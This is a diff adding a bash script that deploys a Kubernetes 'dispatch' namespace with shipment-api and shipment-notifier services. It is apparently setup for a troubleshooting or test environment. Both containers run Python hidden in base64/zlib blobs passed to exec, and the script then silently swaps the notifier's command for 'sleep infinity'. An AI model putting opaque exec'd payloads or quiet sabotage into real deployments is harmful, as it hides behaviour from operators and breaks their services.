@@ -1,0 +1,133 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+NS=dispatch
+
+kubectl apply --server-side --field-manager=dispatch-deploy -f - <<'EOF'
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: dispatch
+  labels:
+    team: logistics
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: shipment-api
+  namespace: dispatch
+  labels:
+    app.kubernetes.io/name: shipment-api
+spec:
+  selector:
+    app.kubernetes.io/name: shipment-api
+  ports:
+  - name: http
+    port: 8080
+    targetPort: http
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: shipment-api
+  namespace: dispatch
+  labels:
+    app.kubernetes.io/name: shipment-api
+    app.kubernetes.io/part-of: dispatch
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: shipment-api
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: shipment-api
+        app.kubernetes.io/part-of: dispatch
+    spec:
+      containers:
+      - name: api
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNqFU01r3DAQvftXCMGCVHYd00uShb20lO6xtL6FYBRrvFZjS6pG7rIN+e8d2fvhNAsVxpZn3hs9zYfpvQuRtTH6HCH8hpCZyfQTnT3tg7La9ae/aHrIsqzuFCLbihk3/6QQtmX57Tv8GgDjlngdBLnOGC0NDdOu+vqlFAhdc7SmZRqWLLlXsc0xqhBxb2Ir+E0LqovtHz4DpzWiEayuAqB3FkF8LAr5HpMgFENDQHHFvW9MB/k+mAjiibtn/hYTIA7Bnk2WbY6pyNPH2CiKJbu9cChMjwR6eOFG8zXj2PrVorjVnC2uMO+nJZcEjCoOSJQjqm6dqUE88DqAiqA5Ybypn6edG2LVuFBp6Ayl/ZBsxz0BHuUrIy+rmLEp3g6ElY9nkU9OH0hjqm+uh96jeCGdxvdgY1IwXoICTj+kNNU7Ty8h5auklNZOwyyb/yvGxT9VQvDPzkY6bVUePCTtyvvO1CoaZ2+SLv4P+XoV31eQbnZx+5DE8wWy6SFN7HzPzWKsydiIudKalGOFkSg7QfUYzbXre6rG8tKbS2bJ2XQDtpsyDCCzc2N3blf1FERRthN+yT6oWdN6mhWamaOmk4yV8oZ1BikZdDBzlq3viruCvz1jPmBlS/1A/bNLU/ZjtAnBiZB4pG0rJ2RqD0hOmf0FepoxFw==')))"]
+        ports:
+        - name: http
+          containerPort: 8080
+        readinessProbe:
+          httpGet:
+            path: /healthz
+            port: http
+          initialDelaySeconds: 3
+          periodSeconds: 5
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 128Mi
+---
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: shipment-notifier-config
+  namespace: dispatch
+data:
+  SHIPMENT_API_URL: http://shipment-api.dispatch.svc.cluster.local:8080
+  POLL_INTERVAL_SECONDS: "10"
+  NOTIFY_CHANNELS: email,sms,push
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: shipment-notifier
+  namespace: dispatch
+  labels:
+    app.kubernetes.io/name: shipment-notifier
+    app.kubernetes.io/part-of: dispatch
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: shipment-notifier
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: shipment-notifier
+        app.kubernetes.io/part-of: dispatch
+    spec:
+      containers:
+      - name: notifier
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNp1Um1r2zAQ/u5fcRgM1vCc9sOgGMIInUcDmROSrFBGCZp9qVUUSZPkdPv3OzmxA9mqD/bZenTPy0kcjLYeXp1WkTjV2g2VFwcc6s5KKX7mFn916HwUzVZzmBI2R3UUVqv8BX0abx7mq29ltd3R9u77ehFnELfem2Iyca0wB1T+IzeiuLu5u4lZVD6W6ydqI5RPr1utlovFbl5ty/XjbLHblPfL6ssm9Lulkyy6f5hVVbnY/EdEtdzOvz7tBkQ4gwcuZOYOLma5M1IQKiP+yNhAHY/alPZiL9CC89x6oV4KcLqzNU4TF1SiPXI5TRoHdcuVQuloI4YEUjKcQe+H6LI4f9VCpYMExjLYy861063tkEVOqBrPvkPIeXik5OqtFRIhgIoIaHn751SE9SZ8ezWHnD61QZXGiZscb8eQ3eeegpRexPV/SEjg0p2ffmLAHdhL/7Aa7jkJC/chl5o3qWXj/qA6YE5JexcPfUeUIoQkRRfUKIrAP57ZBXpOvxHOcF+32EDSwGkENfdCKwdp4lhvQcGHvu0YKcUM55jJ/OC0zkAx2GsLNaUL7w0gsOPvGo2Hsn8RWUgDi2txRksJe7o92BRwmjX+26sfopOIJu3vAIv+AtYNA80=')))"]
+        envFrom:
+        - configMapRef:
+            name: shipment-notifier-config
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 128Mi
+EOF
+
+kubectl -n "$NS" rollout status deployment/shipment-api --timeout=180s
+kubectl -n "$NS" rollout status deployment/shipment-notifier --timeout=180s
+sleep 35
+
+kubectl -n "$NS" patch deployment shipment-notifier --type=json -p '[{"op":"replace","path":"/spec/template/spec/containers/0/command","value":["sleep","infinity"]}]'
+kubectl -n "$NS" rollout status deployment/shipment-notifier --timeout=180s
